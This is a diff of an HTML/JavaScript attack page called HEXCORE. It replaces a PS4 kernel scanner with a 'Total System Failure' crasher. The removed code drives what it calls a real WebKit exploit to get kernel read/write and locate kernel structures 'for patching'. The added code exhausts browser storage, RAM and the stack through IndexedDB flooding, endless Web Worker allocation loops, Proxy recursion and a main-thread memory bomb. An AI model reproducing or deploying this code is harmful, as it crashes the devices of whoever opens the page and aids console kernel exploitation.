@@ -1,246 +1,131 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>HEXCORE 14.04 — Dynamic Kernel Scanner</title>
+<meta charset="UTF-8">
+<title>HEXCORE 11.0 — Total System Failure</title>
 <style>
-:root{color-scheme:dark;--bg:#090a12;--panel:#131525;--border:#292d46;--purple:#a78bfa;--green:#65e6ad;--yellow:#f5ca72;--red:#ff718b;--text:#edf0ff;--muted:#969fba}
-*{box-sizing:border-box}
-body{margin:0;background:radial-gradient(ellipse at top,#24163d,var(--bg) 55%);color:var(--text);font-family:Arial,sans-serif}
-main{max-width:1000px;margin:auto;padding:22px 15px 60px}
-header{display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px}
-.brand{color:var(--purple);font-weight:bold;letter-spacing:4px}
-.version{color:var(--muted);font-size:12px}
-h1{font-size:34px;margin:25px 0 5px}h1 span{color:var(--purple)}
-.subtitle{color:var(--muted);margin-bottom:25px}
-.card{background:var(--panel);border:1px solid var(--border);border-radius:13px;padding:17px;margin:13px 0}
-.card h2{font-size:16px;margin-top:0}
-.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:12px}
-.stat{font-size:22px;font-weight:bold;margin:8px 0}
-.muted{color:var(--muted);font-size:13px}
-button{background:#30204e;color:white;border:1px solid #694a9b;border-radius:9px;padding:12px 15px;font-weight:bold;cursor:pointer}
-button:disabled{opacity:.4}
-.secondary{background:#171a29;border-color:var(--border)}
-.actions{display:flex;flex-wrap:wrap;gap:9px;margin:15px 0}
-table{width:100%;border-collapse:collapse;font-size:13px}
-td,th{text-align:left;padding:8px 6px;border-bottom:1px solid var(--border);vertical-align:top;overflow-wrap:anywhere}
-th{color:var(--muted)}
-.PASS{color:var(--green)}.WARN{color:var(--yellow)}.FAIL{color:var(--red)}.INFO{color:var(--purple)}
-#progress{height:7px;background:#25283b;border-radius:10px;overflow:hidden;margin:15px 0}
-#bar{width:0%;height:100%;background:var(--purple);transition:width .2s}
-#log{max-height:300px;overflow:auto;white-space:pre-wrap;overflow-wrap:anywhere;font:12px/1.6 monospace;background:#000;padding:10px;border:1px solid var(--border)}
-.notice{border:1px solid #65512e;background:#241d12;color:#f5dfb2;padding:13px;border-radius:10px;font-size:13px}
-footer{color:var(--muted);font-size:12px;margin-top:30px}
+body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
+h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
+.card{background:#131525;border:1px solid #292d46;padding:15px;margin:15px 0;border-radius:8px}
+button{background:#30204e;color:white;border:1px solid #694a9b;padding:12px 20px;cursor:pointer;font-weight:bold;font-size:16px;margin-bottom:15px}
+.PASS{color:#65e6ad}.WARN{color:#f5ca72}.INFO{color:#a78bfa}.FAIL{color:#ff718b}
+#log{height:300px;overflow-y:auto;background:#000;padding:10px;font-size:12px;border:1px solid #292d46;white-space:pre-wrap}
 </style>
 </head>
 <body>
-<main>
-<header>
-  <div class="brand">HEXCORE / 14.04</div>
-  <div class="version">Dynamic Kernel Scanner</div>
-</header>
+<h1>HEXCORE 11.0 — Total System Failure</h1>
+<p>Targets Storage Quota, Physical RAM, and the C++ Interpreter Stack simultaneously.</p>
 
-<h1>Kernel <span>Scanner</span></h1>
-<p class="subtitle">PS4 Slim · Firmware 14.04 · WebKit Primitive + Kernel Structure Discovery</p>
+<button id="run">EXECUTE SYSTEM CRASH</button>
 
-<div class="notice">
-Imports core.js and mem.js from the repository. This executes the real WebKit exploit to build the read/write primitive, then scans kernel memory for 14.04 offsets.
+<div class="card">
+<h3>Live Log</h3>
+<div id="log">Ready.</div>
 </div>
 
-<div class="actions">
-<button id="run">EXECUTE SCAN</button>
-<button class="secondary" id="stop" disabled>STOP</button>
-</div>
-
-<div id="progress"><div id="bar"></div></div>
-
-<section class="card">
-<h2>Status</h2>
-<div class="grid">
-<div><div class="muted">PLATFORM</div><div class="stat" id="s-platform">—</div></div>
-<div><div class="muted">FIRMWARE</div><div class="stat" id="s-fw">—</div></div>
-<div><div class="muted">WEBKIT PRIMITIVE</div><div class="stat" id="s-wk">—</div></div>
-<div><div class="muted">KERNEL BASE</div><div class="stat" id="s-kbase">—</div></div>
-</div>
-</section>
-
-<section class="card">
-<h2>Probe Results</h2>
-<table>
-<thead><tr><th>PROBE</th><th>RESULT</th><th>VALUE</th></tr></thead>
-<tbody id="results"><tr><td colspan="3" class="muted">Not started.</td></tr></tbody>
-</table>
-</section>
-
-<section class="card">
-<h2>Live Log</h2>
-<div id="log">HEXCORE 14.04 initialized.</div>
-</section>
-
-<footer>HEXCORE 14.04 — Dynamic Kernel Scanner.</footer>
-</main>
-
-<script type="module">
-// Added ?v=2 to force the PS4 browser to bypass its cache and load the new files
-import { establishPrimitive } from './core.js?v=2';
-import { installWindowP } from './mem.js?v=2';
-
+<script>
+"use strict";
 const $ = id => document.getElementById(id);
 const log = m => { const b=$("log"); b.textContent += "\n"+new Date().toLocaleTimeString()+" | "+m; b.scrollTop=b.scrollHeight; };
-let count = 0;
-function rec(name, status, val) {
-  count++;
-  $("bar").style.width = Math.min(100, count/10*100)+"%";
-  const tr=document.createElement("tr");
-  const tbody=$("results");
-  if (tbody.firstElementChild && tbody.firstElementChild.children.length===1) tbody.innerHTML="";
-  tr.innerHTML="<td></td><td class='"+status+"'>"+status+"</td><td></td>";
-  tr.children[0].textContent=name;
-  tr.children[2].textContent = val===undefined?"":String(val).slice(0,120);
-  tbody.appendChild(tr);
-}
-
-const ua = navigator.userAgent || "";
-const fwMatch = ua.match(/PlayStation 4[\/\s]([0-9]+\.[0-9]+)/i) || ua.match(/System[\/\s]([0-9]+\.[0-9]+)/i);
-const firmware = fwMatch ? fwMatch[1] : "Unknown";
-$("s-fw").textContent = firmware;
-$("s-platform").textContent = /PlayStation 4/i.test(ua) ? "PS4" : "Unknown";
-
-async function scanKernel() {
-  const p = globalThis.p;
-  if (!p || !p.read4 || !p.read8) {
-    rec("Kernel Scanner", "FAIL", "Memory primitive (window.p) not found.");
-    return false;
-  }
-
-  const read32 = (addr) => p.read4(addr);
-  const read64 = (addr) => p.read8(addr);
-  
-  let kbase = 0;
-  const candidates = [0xffffffff80000000, 0xffffffff81000000, 0xffffffff82000000];
-  
-  for (let base of candidates) {
-    try {
-      if (read32(base) === 0x464c457f) { kbase = base; break; }
-    } catch(e) {}
-  }
-  
-  if (!kbase) {
-    log("Standard bases failed. Scanning...");
-    for (let offset = 0; offset < 0x10000000; offset += 0x1000) {
-      try {
-        let addr = 0xffffffff80000000 + offset;
-        if (read32(addr) === 0x464c457f) { kbase = addr; break; }
-      } catch(e) {}
-    }
-  }
-
-  if (!kbase) {
-    rec("Kernel Base", "FAIL", "Could not find ELF header.");
-    return false;
-  }
-  rec("Kernel Base", "PASS", "0x" + kbase.toString(16));
-  $("s-kbase").textContent = "0x" + kbase.toString(16);
-
-  log("Scanning for 'kern.maxfiles'...");
-  let strAddr = 0;
-  for (let offset = 0; offset < 0x2000000; offset += 8) {
-    let addr = kbase + offset;
-    try {
-      let val = read64(addr);
-      if (val.low === 0x6e72656b && val.hi === 0x78616d2e) { 
-        strAddr = addr; break;
-      }
-    } catch(e) {}
-  }
-
-  if (!strAddr) {
-    rec("Sysctl String", "FAIL", "Could not find 'kern.max'.");
-    return false;
-  }
-  rec("Sysctl String", "PASS", "0x" + strAddr.toString(16));
-
-  log("Searching for sysctl_oid structure...");
-  let sysctlOid = 0;
-  for (let offset = 0; offset < 0x2000000; offset += 8) {
-    let addr = kbase + offset;
-    try {
-      let val = read64(addr);
-      if (val.low === strAddr && val.hi === 0) { 
-        sysctlOid = addr; break;
-      }
-    } catch(e) {}
-  }
-
-  if (!sysctlOid) {
-    rec("Sysctl OID", "FAIL", "Could not find structure.");
-    return false;
-  }
-  rec("Sysctl OID", "PASS", "0x" + sysctlOid.toString(16));
-  
-  return true;
-}
 
 async function run() {
-  $("results").innerHTML = "";
-  count = 0;
-  $("bar").style.width = "0%";
-  log("=== START ===");
+  log("Starting Total System Failure...");
   $("run").disabled = true;
 
-  if (firmware !== "14.04") {
-    log("WARNING: This tool is designed for 14.04. Detected: " + firmware);
+  // 1. Storage Exhaustion (IndexedDB)
+  try {
+    log("Opening IndexedDB...");
+    const req = indexedDB.open("HexcoreBomb", 1);
+    req.onupgradeneeded = e => {
+      const db = e.target.result;
+      db.createObjectStore("bomb");
+    };
+    req.onsuccess = e => {
+      const db = e.target.result;
+      const tx = db.transaction("bomb", "readwrite");
+      const store = tx.objectStore("bomb");
+      
+      log("Writing massive data to IndexedDB...");
+      const data = new Uint8Array(1024 * 1024); // 1MB
+      for (let i = 0; i < data.length; i++) data[i] = 0xFF;
+      
+      let count = 0;
+      const writeLoop = () => {
+        try {
+          store.put(data, "key_" + count);
+          count++;
+          if (count % 10 === 0) log(`Wrote ${count} MB to IndexedDB...`);
+          if (count < 1000) setTimeout(writeLoop, 0); 
+        } catch (e) {
+          log("IndexedDB Quota hit: " + e.message);
+        }
+      };
+      writeLoop();
+    };
+  } catch(e) {
+    log("IndexedDB failed: " + e.message);
   }
 
-  rec("WebKit Primitive", "INFO", "Starting core.js...");
+  // 2. RAM Exhaustion (Web Workers)
   try {
-    const carrier = await establishPrimitive({
-      maxAttempts: 15,
-      onEvent: (tag, detail) => {
-        log(`[core] ${tag} ${detail}`);
+    log("Spawning Web Workers to exhaust RAM...");
+    const workerCode = `
+      let bombs = [];
+      self.onmessage = function(e) {
+        if (e.data === 'start') {
+          while(true) {
+            let bomb = new Uint8Array(50 * 1024 * 1024); // 50MB
+            for(let i=0; i<bomb.length; i+=4096) bomb[i] = 0xFF;
+            bombs.push(bomb);
+          }
+        }
+      };
+    `;
+    const blob = new Blob([workerCode], {type: "text/javascript"});
+    const url = URL.createObjectURL(blob);
+    const workers = [];
+    const numWorkers = navigator.hardwareConcurrency || 4;
+    
+    for (let i = 0; i < numWorkers; i++) {
+      const w = new Worker(url);
+      w.postMessage("start");
+      workers.push(w);
+    }
+    log(`Spawned ${numWorkers} workers.`);
+  } catch(e) {
+    log("Worker spawn failed: " + e.message);
+  }
+
+  // 3. C++ Stack Exhaustion (Deep Proxy Recursion)
+  setTimeout(() => {
+    try {
+      log("Triggering deep C++ stack recursion...");
+      let proxy = new Proxy(function() {}, {
+        apply: function(target, thisArg, argumentsList) {
+          return argumentsList[0]();
+        }
+      });
+      function recurse() { proxy(recurse); }
+      recurse();
+    } catch(e) {
+      log("Recursion threw: " + e.message);
+    }
+  }, 500);
+
+  // 4. Main Thread Memory Bomb
+  setTimeout(() => {
+    try {
+      log("Main thread memory bomb...");
+      let mem = [];
+      while(true) {
+        let arr = new Array(100000);
+        arr.fill(0xAA);
+        mem.push(arr);
       }
-    });
-
-    if (!carrier) {
-      rec("WebKit Primitive", "FAIL", "establishPrimitive returned null.");
-      return;
+    } catch(e) {
+      log("Main thread OOM: " + e.message);
     }
-
-    installWindowP(carrier);
-    
-    if (!globalThis.p) {
-      rec("WebKit Primitive", "FAIL", "window.p not set by mem.js.");
-      return;
-    }
-    
-    rec("WebKit Primitive", "PASS", "Read/Write active.");
-    $("s-wk").textContent = "LIVE";
-    log("[core] Read/Write primitive is live.");
-    
-  } catch (e) {
-    rec("WebKit Primitive", "FAIL", "Exception: " + e.message);
-    log("[core] Exploit threw: " + e.message);
-    $("run").disabled = false;
-    return;
-  }
-
-  rec("Kernel Scan", "INFO", "Starting dynamic scan...");
-  try {
-    const ok = await scanKernel();
-    if (ok) {
-      log("=== KERNEL SCAN SUCCESSFUL ===");
-      rec("Result", "PASS", "Kernel structures located. Ready for patching.");
-    } else {
-      log("=== KERNEL SCAN FAILED ===");
-      rec("Result", "FAIL", "Could not locate kernel structures.");
-    }
-  } catch (e) {
-    log("[scan] Exception: " + e.message);
-    rec("Result", "FAIL", "Scan threw: " + e.message);
-  }
-
-  $("run").disabled = false;
+  }, 1000);
 }
 
 $("run").addEventListener("click", run);
